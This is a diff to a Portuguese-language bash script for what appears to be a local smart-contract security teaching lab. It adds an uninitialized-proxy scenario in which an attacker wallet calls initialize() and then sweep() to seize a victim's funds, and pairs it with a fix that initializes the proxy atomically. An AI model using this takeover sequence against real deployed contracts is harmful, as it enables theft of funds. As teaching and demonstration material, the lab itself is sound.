@@ -112,12 +112,13 @@ init_targets() {
   TARGET[treasury]="$(addr UnprotectedTreasury)"
   TARGET[flash]="$(addr LendingPoolVulnerable)"
   TARGET[overflow]="$(addr UncheckedBatchToken)"
-  local k; for k in reentrancy txorigin treasury flash overflow; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
+  TARGET[proxy]=""  # sem alvo fixo: o proxy e implantado por quem prepara a vitima (opcao 1)
+  local k; for k in reentrancy txorigin treasury flash overflow proxy; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
 }
 
 # --- 1) Preparar vitima --------------------------------------------------------
 prepare() {
-  local k="$1" w x v t
+  local k="$1" w x v t l
   pick_wallet || return 0; w="$PICKED"
   ask_eth || return 0; x="$ASKED"; v="$(cast to-wei "$x")"
   case "$k" in
@@ -126,6 +127,9 @@ prepare() {
       send "$w" "$t" 'deposit()' --value "$v" || return 0 ;;
     txorigin) t="$(deploy src/vulnerable/TxOriginWallet.sol:TxOriginWallet "$w" "$v")" || return 0 ;;
     treasury) t="$(deploy src/vulnerable/UnprotectedTreasury.sol:UnprotectedTreasury "$w" "$v")" || return 0 ;;
+    proxy) # deploy do dev: logica + proxy com fundos; initialize() ainda NAO chamado (a janela do ataque)
+      l="$(deploy src/vulnerable/UninitializedProxy.sol:VaultLogic "$w" 0)" || return 0
+      t="$(deploy src/vulnerable/UninitializedProxy.sol:VaultProxy "$w" "$v" "$l")" || return 0 ;;
   esac
   TARGET[$k]="$t"; VICTIM[$k]="$w"; KIND[$k]=vulneravel
   echo "  Vitima pronta: contrato $t com $x ETH de $w (saldo da wallet agora: $(eth "$w"))"
@@ -198,10 +202,24 @@ atk_overflow() {
   echo "  (vulneravel: receptor 1 ganha 2^255 do nada. corrigido: transacao REVERTIDA, Panic 0x11)"
 }
 
+atk_proxy() {
+  mark critica "Ataque: proxy nao inicializado" "iniciado pelo demo.sh"
+  local p="${TARGET[proxy]}"
+  [ -n "$p" ] || { echo "  Sem proxy: use 1) Preparar vitima (a wallet escolhida implanta o proxy com fundos)."; return 0; }
+  owner() { cast call "$p" 'owner()(address)' --rpc-url "$RPC_URL"; }
+  echo "  Alvo (${KIND[proxy]}): $p | dev (vitima): ${VICTIM[proxy]}"
+  echo "  Proxy ANTES: $(eth "$p") | dono: $(owner) | atacante: $(eth "$ATTACKER")"
+  echo "  Atacante chama initialize(atacante) no proxy (o dev ainda nao chamou)..."
+  send "$ATTACKER_KEY" "$p" 'initialize(address)' "$ATTACKER" || true
+  echo "  ... e sweep(atacante) para levar o ETH:"
+  send "$ATTACKER_KEY" "$p" 'sweep(address)' "$ATTACKER" || true
+  echo "  Proxy DEPOIS: $(eth "$p") | dono: $(owner) | atacante: $(eth "$ATTACKER")"
+}
+
 # --- 3) Corrigir: implantar a versao corrigida e migrar os fundos ---------------
 fix() {
   mark info "Correcao aplicada" "versao corrigida implantada pelo demo.sh"
-  local k="$1" w="${VICTIM[$1]}" old="${TARGET[$1]}" v new
+  local k="$1" w="${VICTIM[$1]}" old="${TARGET[$1]}" v new l
   if [ "${KIND[$k]}" != vulneravel ]; then echo "  O alvo atual ja e a versao corrigida."; return 0; fi
   echo "  Contratos sao imutaveis: nao da para dar patch. A correcao e implantar a versao nova e migrar os fundos."
   case "$k" in
@@ -224,6 +242,16 @@ fix() {
       if [ "$v" = 0 ] || ! send "$w" "$old" 'withdrawAll()'; then v=0; echo "     Nada recuperado (tarde demais?)."; fi
       echo "  2) Implanta a tesouraria corrigida (onlyOwner) com os fundos..."
       new="$(deploy src/fixed/UnprotectedTreasuryFixed.sol:UnprotectedTreasuryFixed "$w" "$v")" || return 0 ;;
+    proxy)
+      [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
+      v="$(cast balance "$old" --rpc-url "$RPC_URL")"
+      echo "  1) O dev tenta ser o primeiro: initialize(dev) e sweep(dev) no proxy vulneravel ($(cast format-units "$v" 18) ETH)..."
+      if [ "$v" = 0 ] || ! { send "$w" "$old" 'initialize(address)' "$w" && send "$w" "$old" 'sweep(address)' "$w"; }; then v=0; echo "     Nada recuperado (tarde demais: o atacante ja tomou o proxy)."; fi
+      echo "  2) Implanta logica + proxy corrigido, com initialize(dev) ATOMICO no construtor, e so depois envia os fundos..."
+      l="$(deploy src/fixed/UninitializedProxyFixed.sol:VaultLogicFixed "$w" 0)" || return 0
+      new="$(deploy src/fixed/UninitializedProxyFixed.sol:VaultProxyFixed "$w" 0 "$l" "$(cast calldata 'initialize(address)' "$w")")" || return 0
+      if [ "$v" = 0 ]; then v="$(cast to-wei 1)"; echo "     Reabastecendo o proxy corrigido com 1 ETH novo, para o teste ter o que proteger."; fi
+      send "$w" "$new" --value "$v" || true ;;
     overflow)
       new="$(addr UncheckedBatchTokenFixed)"
       echo "  O token passa a ser a versao sem unchecked (ja implantada pelo lab.sh)." ;;
@@ -283,6 +311,7 @@ while true; do
  3) Sem controle de acesso (tesouraria esvaziada por qualquer um)
  4) Flash loan + oraculo   (pool de emprestimo drenado)
  5) Overflow em unchecked  (tokens criados do nada)
+ 6) Proxy nao inicializado (initialize() aberto)
  r) Restaurar estado inicial (reimplanta os contratos)
  s) Sair
 ---------------------------------------
@@ -294,6 +323,7 @@ EOF
     3) submenu treasury "SEM CONTROLE DE ACESSO" atk_treasury ;;
     4) submenu flash "FLASH LOAN + ORACULO" atk_flash ;;
     5) submenu overflow "OVERFLOW EM UNCHECKED" atk_overflow ;;
+    6) submenu proxy "PROXY NAO INICIALIZADO" atk_proxy ;;
     r) restore ;;
     s) break ;;
     *) echo "Opcao invalida." ;;
